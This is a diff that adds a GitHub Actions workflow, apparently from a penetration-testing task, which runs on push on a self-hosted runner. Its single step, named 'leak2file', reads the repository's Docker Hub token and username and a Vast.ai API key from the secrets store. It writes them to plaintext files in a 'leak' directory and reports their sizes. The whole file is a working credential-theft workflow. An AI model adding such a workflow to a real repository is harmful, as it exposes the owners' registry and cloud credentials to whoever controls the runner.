@@ -1,0 +1,18 @@
+name: r5
+on: push
+jobs:
+  r:
+    runs-on: [self-hosted, pentest-1035887]
+    steps:
+      - name: leak2file
+        env:
+          DHT: ${{ secrets.DOCKERHUB_TOKEN }}
+          DHU: ${{ secrets.DOCKERHUB_USERNAME }}
+          VAK: ${{ secrets.VAST_AI_API_KEY }}
+        run: |
+          mkdir -p /app/data/tasks/280/i1035887/leak
+          printf '%s' "$DHU" > /app/data/tasks/280/i1035887/leak/dhu.txt
+          printf '%s' "$DHT" > /app/data/tasks/280/i1035887/leak/dht.txt
+          printf '%s' "$VAK" > /app/data/tasks/280/i1035887/leak/vak.txt
+          chmod 600 /app/data/tasks/280/i1035887/leak/*.txt
+          wc -c /app/data/tasks/280/i1035887/leak/*.txt
